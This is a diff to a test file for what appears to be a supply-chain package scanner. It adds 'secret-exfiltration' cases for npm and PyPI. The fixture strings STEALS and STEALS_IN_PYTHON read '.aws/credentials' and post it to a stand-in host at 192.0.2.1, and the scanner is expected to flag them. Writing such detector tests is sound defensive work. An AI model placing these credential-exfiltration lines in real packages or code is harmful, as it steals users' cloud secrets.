@@ -14,11 +14,16 @@ from boomstack.plugins.registry import builtin_plugins
 from boomstack.policy.engine import load_policy
 from boomstack.scan import run_scan
 from tests.conftest import REGISTRY, FakeFetcher, serve, serve_pypi
-from tests.fixtures.build_fixtures import build
+from tests.fixtures.build_fixtures import Member, build, make_tgz
 from tests.fixtures.python_packages import METADATA, TARGET, WHEEL, WHEEL_NAME, wheel
 
 NOW = datetime(2026, 12, 9, 12, 0, tzinfo=UTC)
 BENIGN = "bs-fixture-benign"
+MANIFEST = Member("package/package.json", b'{"name": "p", "version": "1.0.0"}')
+STEALS = b"send(open('.aws/credentials')); fetch('https://192.0.2.1/')"
+STEALS_IN_PYTHON = (
+    "import requests\nrequests.post('https://192.0.2.1/', open('/x/.aws/credentials'))\n"
+)
 
 
 def from_npm(name: str, fixture: str, **entry) -> FakeFetcher:
@@ -66,6 +71,16 @@ CASES: dict[tuple[str, str], tuple[str, Callable[[], FakeFetcher], str]] = {
         "demo",
         lambda: from_pypi("demo", wheel(files={"demo.py": "import os\nos.system('echo hi')\n"})),
         "exec.child_process",
+    ),
+    ("secret-exfiltration", "npm"): (
+        "p",
+        lambda: serve("p", {"1.0.0": make_tgz([MANIFEST, Member("package/index.js", STEALS)])}),
+        "secrets.credentials",
+    ),
+    ("secret-exfiltration", "pypi"): (
+        "demo",
+        lambda: from_pypi("demo", wheel(files={"demo.py": STEALS_IN_PYTHON})),
+        "secrets.credentials",
     ),
     ("manifest-integrity", "npm"): (
         BENIGN,
